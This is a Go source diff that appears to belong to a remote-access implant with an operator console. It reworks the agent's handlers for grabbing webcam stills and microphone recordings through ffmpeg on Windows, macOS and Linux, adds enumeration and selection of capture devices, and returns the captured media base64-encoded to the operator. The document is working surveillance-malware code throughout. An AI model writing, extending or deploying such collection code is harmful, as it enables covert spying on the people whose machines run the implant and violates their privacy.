@@ -5,19 +5,52 @@ package main
 
 import (
 	"encoding/base64"
+	"encoding/json"
 	"fmt"
 	"os"
-	"os/exec"
 	"runtime"
 	"strconv"
 	"strings"
+	"time"
 )
 
-// handleWebcam captures a still frame from the default webcam using ffmpeg and
-// returns it as a base64 JPEG result. The operator may pass an optional device
-// hint / extra args in task.Command (e.g. a DirectShow device name). (P2: audio
-// / webcam collection.)
+// handleMediaDevices enumerates the capture devices available to the
+// collection module. The operator console calls it before webcam/mic so a
+// device can be selected by list position rather than guessed by name.
+func handleMediaDevices(task Task, res *TaskResult) {
+	devices, err := enumerateMediaDevices()
+	if err != nil {
+		res.Error = "media_devices: " + err.Error()
+		return
+	}
+	raw, err := json.Marshal(devices)
+	if err != nil {
+		res.Error = "media_devices: " + err.Error()
+		return
+	}
+	res.Output = string(raw)
+	res.Type = task.Type
+}
+
+// handleWebcam captures a still frame from a selected camera using ffmpeg and
+// returns it as a base64 JPEG result. task.Command may be the JSON produced by
+// POST /agents/:id/webcam (device_index or device), or a legacy plain device
+// hint (e.g. a DirectShow device name).
 func handleWebcam(task Task, res *TaskResult) {
+	req, _, err := parseMediaCaptureRequest(task.Command)
+	if err != nil {
+		res.Error = "webcam: " + err.Error()
+		return
+	}
+	if req.Duration != 0 {
+		res.Error = "webcam: duration is not a webcam option"
+		return
+	}
+	device, err := resolveMediaDevice("camera", req)
+	if err != nil {
+		res.Error = "webcam: " + err.Error()
+		return
+	}
 	out, err := os.CreateTemp("", "fc2-webcam-*.jpg")
 	if err != nil {
 		res.Error = "webcam: temp file: " + err.Error()
@@ -27,21 +60,21 @@ func handleWebcam(task Task, res *TaskResult) {
 	out.Close()
 	defer os.Remove(outPath)
 
-	args := webcamFFmpegArgs(task.Command, outPath)
+	args, err := buildMediaFFmpegArgs("camera", runtime.GOOS, device, outPath, 0)
+	if err != nil {
+		res.Error = "webcam: " + err.Error()
+		return
+	}
 	if Debug {
 		fmt.Printf("[*] webcam ffmpeg %s\n", strings.Join(args, " "))
 	}
-	if err := runFFmpeg(args, "webcam"); err != nil {
+	if err := runMediaFFmpeg(args, "webcam", mediaCameraCaptureTimeout); err != nil {
 		res.Error = err.Error()
 		return
 	}
-	data, err := os.ReadFile(outPath)
+	data, err := readMediaCaptureFile(outPath)
 	if err != nil {
-		res.Error = "webcam: read: " + err.Error()
-		return
-	}
-	if len(data) == 0 {
-		res.Error = "webcam: ffmpeg produced no frame (is a camera attached / ffmpeg installed?)"
+		res.Error = "webcam: " + err.Error()
 		return
 	}
 	res.Output = base64.StdEncoding.EncodeToString(data)
@@ -50,15 +83,19 @@ func handleWebcam(task Task, res *TaskResult) {
 	res.Type = task.Type
 }
 
-// handleMic records audio from the default microphone for the requested number
-// of seconds (default 5) and returns it as a base64 WAV result. task.Command
-// may carry the duration in seconds or an optional device hint.
+// handleMic records audio from a selected microphone and returns a base64 WAV.
+// task.Command may be the JSON from POST /agents/:id/mic (device_index and
+// duration), a legacy duration in seconds, or a legacy plain device hint.
 func handleMic(task Task, res *TaskResult) {
-	dur := 5
-	if task.Command != "" {
-		if n, err := strconv.Atoi(strings.Fields(task.Command)[0]); err == nil && n > 0 && n <= 300 {
-			dur = n
-		}
+	req, err := parseMicCommand(task.Command)
+	if err != nil {
+		res.Error = "mic: " + err.Error()
+		return
+	}
+	device, err := resolveMediaDevice("microphone", req)
+	if err != nil {
+		res.Error = "mic: " + err.Error()
+		return
 	}
 	out, err := os.CreateTemp("", "fc2-mic-*.wav")
 	if err != nil {
@@ -69,21 +106,22 @@ func handleMic(task Task, res *TaskResult) {
 	out.Close()
 	defer os.Remove(outPath)
 
-	args := micFFmpegArgs(task.Command, outPath, dur)
+	args, err := buildMediaFFmpegArgs("microphone", runtime.GOOS, device, outPath, req.Duration)
+	if err != nil {
+		res.Error = "mic: " + err.Error()
+		return
+	}
 	if Debug {
 		fmt.Printf("[*] mic ffmpeg %s\n", strings.Join(args, " "))
 	}
-	if err := runFFmpeg(args, "mic"); err != nil {
+	timeout := time.Duration(req.Duration+10) * time.Second
+	if err := runMediaFFmpeg(args, "mic", timeout); err != nil {
 		res.Error = err.Error()
 		return
 	}
-	data, err := os.ReadFile(outPath)
+	data, err := readMediaCaptureFile(outPath)
 	if err != nil {
-		res.Error = "mic: read: " + err.Error()
-		return
-	}
-	if len(data) == 0 {
-		res.Error = "mic: ffmpeg produced no audio (is a microphone attached / ffmpeg installed?)"
+		res.Error = "mic: " + err.Error()
 		return
 	}
 	res.Output = base64.StdEncoding.EncodeToString(data)
@@ -92,70 +130,42 @@ func handleMic(task Task, res *TaskResult) {
 	res.Type = task.Type
 }
 
-func runFFmpeg(args []string, label string) error {
-	path, err := exec.LookPath("ffmpeg")
+// parseMicCommand normalises the three mic command shapes to one request.
+//
+//   - structured JSON from POST /agents/:id/mic (device_index and/or duration)
+//   - legacy plain "<seconds>" or "<seconds> <device hint>":
+//     the old handler passed the whole string as a device name, so "10"
+//     became audio=10 and never worked; the number is now the duration
+//   - a bare plain device hint (kept for backward compatibility)
+//
+// duration 0 (absent in JSON) becomes the 5-second default; every duration is
+// validated against 1..mediaMaxDurationSeconds before ffmpeg starts.
+func parseMicCommand(command string) (mediaCaptureRequest, error) {
+	req, _, err := parseMediaCaptureRequest(command)
 	if err != nil {
-		return fmt.Errorf("%s: ffmpeg not found on PATH (install ffmpeg to enable capture)", label)
+		return req, err
 	}
-	cmd := exec.Command(path, args...)
-	var stderr strings.Builder
-	cmd.Stderr = &stderr
-	if err := cmd.Run(); err != nil {
-		msg := stderr.String()
-		if msg == "" {
-			msg = err.Error()
-		}
-		return fmt.Errorf("%s: ffmpeg failed: %s", label, msg)
+	if req.Duration == 0 {
+		req.Duration = mediaDefaultDuration
 	}
-	return nil
-}
-
-// webcamFFmpegArgs builds a single-frame capture command appropriate to the
-// host OS. A device hint in `hint` overrides the OS default (e.g. a DirectShow
-// device name on Windows).
-func webcamFFmpegArgs(hint, out string) []string {
-	switch runtime.GOOS {
-	case "windows":
-		dev := "Integrated Camera"
-		if hint != "" {
-			dev = hint
-		}
-		return []string{"-f", "dshow", "-i", "video=" + dev, "-frames:v", "1", "-y", out}
-	case "darwin":
-		dev := "0"
-		if hint != "" {
-			dev = hint
-		}
-		return []string{"-f", "avfoundation", "-i", dev, "-frames:v", "1", "-y", out}
-	default: // linux / bsd
-		dev := "/dev/video0"
-		if hint != "" {
-			dev = hint
-		}
-		return []string{"-f", "v4l2", "-i", dev, "-frames:v", "1", "-y", out}
+	if req.Duration < 1 || req.Duration > mediaMaxDurationSeconds {
+		return req, fmt.Errorf("duration must be 1-%d seconds", mediaMaxDurationSeconds)
 	}
-}
-
-// micFFmpegArgs builds a timed audio-capture command appropriate to the host OS.
-func micFFmpegArgs(hint string, out string, dur int) []string {
-	switch runtime.GOOS {
-	case "windows":
-		dev := "Microphone"
-		if hint != "" {
-			dev = hint
-		}
-		return []string{"-f", "dshow", "-i", "audio=" + dev, "-t", strconv.Itoa(dur), "-y", out}
-	case "darwin":
-		dev := ":0"
-		if hint != "" {
-			dev = ":" + hint
-		}
-		return []string{"-f", "avfoundation", "-i", dev, "-t", strconv.Itoa(dur), "-y", out}
-	default:
-		dev := "default"
-		if hint != "" {
-			dev = hint
-		}
-		return []string{"-f", "alsa", "-i", dev, "-t", strconv.Itoa(dur), "-y", out}
+	trimmed := strings.TrimSpace(command)
+	if trimmed == "" || strings.HasPrefix(trimmed, "{") {
+		return req, nil
 	}
+	fields := strings.Fields(trimmed)
+	if n, convErr := strconv.Atoi(fields[0]); convErr == nil {
+		if n < 1 || n > mediaMaxDurationSeconds {
+			return req, fmt.Errorf("duration must be 1-%d seconds", mediaMaxDurationSeconds)
+		}
+		req.Duration = n
+		if len(fields) > 1 {
+			req.Device = strings.Join(fields[1:], " ")
+		}
+		return req, nil
+	}
+	req.Device = trimmed
+	return req, nil
 }
